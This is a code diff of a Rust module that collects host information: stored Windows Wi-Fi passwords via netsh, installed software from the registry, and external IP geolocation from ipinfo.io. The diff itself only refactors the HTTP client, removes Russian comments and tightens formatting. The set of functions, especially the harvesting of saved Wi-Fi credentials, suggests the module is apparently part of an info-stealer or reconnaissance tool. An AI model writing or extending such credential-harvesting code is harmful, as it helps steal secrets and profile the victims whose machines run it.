@@ -22,7 +22,6 @@ pub fn os_info() -> Value {
     })
 }
 
-/// Wi-Fi пароли (Windows: netsh wlan).
 #[cfg(windows)]
 pub fn wifi_passwords() -> Vec<Value> {
     let mut out = Vec::new();
@@ -56,11 +55,8 @@ pub fn wifi_passwords() -> Vec<Value> {
 }
 
 #[cfg(not(windows))]
-pub fn wifi_passwords() -> Vec<Value> {
-    Vec::new()
-}
+pub fn wifi_passwords() -> Vec<Value> { Vec::new() }
 
-/// Список установленного софта (Windows: реестр).
 #[cfg(windows)]
 pub fn installed_software() -> Vec<String> {
     use winreg::enums::*;
@@ -76,9 +72,7 @@ pub fn installed_software() -> Vec<String> {
             for name in key.enum_keys().flatten() {
                 if let Ok(sub) = key.open_subkey(&name) {
                     let disp: String = sub.get_value("DisplayName").unwrap_or_default();
-                    if !disp.is_empty() {
-                        out.push(disp);
-                    }
+                    if !disp.is_empty() { out.push(disp); }
                 }
             }
         }
@@ -87,21 +81,17 @@ pub fn installed_software() -> Vec<String> {
 }
 
 #[cfg(not(windows))]
-pub fn installed_software() -> Vec<String> {
-    Vec::new()
-}
+pub fn installed_software() -> Vec<String> { Vec::new() }
 
-/// Внешний IP + геолокация (через ipinfo.io, без ключа — базовые данные).
 pub fn geo_ip() -> Value {
-    let client = reqwest::blocking::Client::builder()
+    match ureq::get("https://ipinfo.io/json")
         .timeout(std::time::Duration::from_secs(5))
-        .build();
-    if let Ok(c) = client {
-        if let Ok(resp) = c.get("https://ipinfo.io/json").send() {
-            if let Ok(j) = resp.json::<Value>() {
-                return j;
-            }
+        .call()
+    {
+        Ok(resp) => {
+            if let Ok(j) = resp.into_json::<Value>() { return j; }
         }
+        Err(_) => {}
     }
     json!({})
 }
